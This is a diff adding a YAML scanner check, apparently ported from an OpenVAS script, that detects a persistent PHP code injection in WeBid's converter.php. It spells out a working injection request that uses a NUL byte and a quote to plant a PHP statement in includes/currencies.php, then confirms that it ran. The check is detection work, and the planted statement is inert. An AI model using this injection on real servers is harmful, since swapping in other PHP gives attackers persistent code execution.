@@ -1,0 +1,114 @@
+# WeBid converter.php persistent PHP code injection into includes/currencies.php (no CVE)
+#
+# The currency converter of WeBid writes the posted "to" currency code into the generated
+# includes/currencies.php without escaping it, so a NUL byte followed by a quote, "))" and a
+# statement ends the array literal and plants code that runs every time that file is loaded.
+#
+# This feed WRITES to the target and the change is persistent (the generated file keeps the
+# injected statement), so it is tagged `destructive` and only runs when the scan request sets
+# allow_destructive: true. The statement is inert (it prints a number) but the file is not restored.
+#
+# Detection, for each usual folder (web root, /webid, /WeBid):
+#   1. POST <dir>/converter.php action=convert&from=USD&to=%00'));print('NOCTIS'.(a*b).'END');//
+#      (the source holds "a*b", never the product).
+#   2. GET <dir>/includes/currencies.php: the server-computed product in the reply proves the
+#      injected statement executed (QoD 97).
+#
+# Better than the NASL (2011/gb_webid_48554.nasl): the marker is a per-run computed value, so a
+# page that merely echoes the request cannot match.
+#
+# Ported from OpenVAS/Greenbone NVT 2011/gb_webid_48554.nasl (OID 1.3.6.1.4.1.25623.1.0.103186,
+# GPL-2.0-only).
+uid: 3f0c90e0-a026-4be6-af79-7eb70e6032df
+name: "WeBid converter.php persistent PHP code injection"
+description: |
+  WeBid's currency converter writes the posted currency code into includes/currencies.php
+  without sanitizing it, which lets a remote attacker plant PHP code that runs whenever that
+  file is loaded.
+
+  This check is destructive, because it modifies a file of the target persistently: it is
+  skipped unless the scan request sets allow_destructive. It posts, under the web root, /webid
+  and /WeBid, a conversion request whose target currency ends the array literal and adds a
+  statement printing a per-run arithmetic result, then requests includes/currencies.php. The
+  computed result in the reply confirms that the injected statement ran. The statement is inert
+  but stays in the generated file until it is regenerated or restored.
+cves: []
+severity: high
+confidence_base: 0.30
+category: rce
+tags: [webid, php, code-injection, rce, intrusive, destructive]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://www.securityfocus.com/bid/48554"
+  - "OpenVAS/Greenbone NASL 2011/gb_webid_48554.nasl (GPL-2.0-only)"
+
+steps:
+  - id: mint
+    action: script
+    code: '#{ a: rand_int(100000, 999999), b: rand_int(100, 999) }'
+    store_as: m
+
+  - id: mint-prod
+    action: script
+    code: 'm.a * m.b'
+    store_as: prod
+
+  - id: init-inj
+    action: set_var
+    var_name: inj
+    var_value: {status: 0, body: ""}
+    loop:
+      var: dir
+      over: ["", "/webid", "/WeBid"]
+
+  - id: init-cur
+    action: set_var
+    var_name: cur
+    var_value: {status: 0, body: ""}
+
+  - id: inject
+    action: http_request
+    method: POST
+    path: "{{dir}}/converter.php"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    headers:
+      Content-Type: "application/x-www-form-urlencoded"
+    body: "action=convert&from=USD&to=%00%27%29%29%3Bprint%28%27NOCTIS%27.%28{{m.a}}*{{m.b}}%29.%27END%27%29%3B%2F%2F"
+    store_as: inj
+
+  - id: read-currencies
+    action: http_request
+    method: GET
+    path: "{{dir}}/includes/currencies.php"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    store_as: cur
+
+  - id: verify
+    action: script
+    code: |
+      let b = if type_of(cur.body) == "string" { cur.body } else { "" };
+      cur.status == 200 && b.contains("NOCTIS" + prod + "END")
+    store_as: hit
+
+  - id: report
+    action: match
+    source: cur.body
+    pattern: "NOCTIS[0-9]+END"
+    condition: "hit == true"
+    on_match:
+      stop: true
+      finding:
+        title: "WeBid converter.php persistent PHP code injection"
+        description: "The currency converter of WeBid writes the posted currency code into includes/currencies.php without escaping, and an injected statement was executed when that file was requested."
+        remediation: "Update WeBid to a release that validates the currency code, then regenerate or restore includes/currencies.php to remove the injected statement."
+        confidence_delta: 0.65
+        qod: 97
+        evidence: "POST {{dir}}/converter.php with a crafted to= value, then GET {{dir}}/includes/currencies.php returned NOCTIS{{prod}}END ({{m.a}}*{{m.b}} computed by the server)"
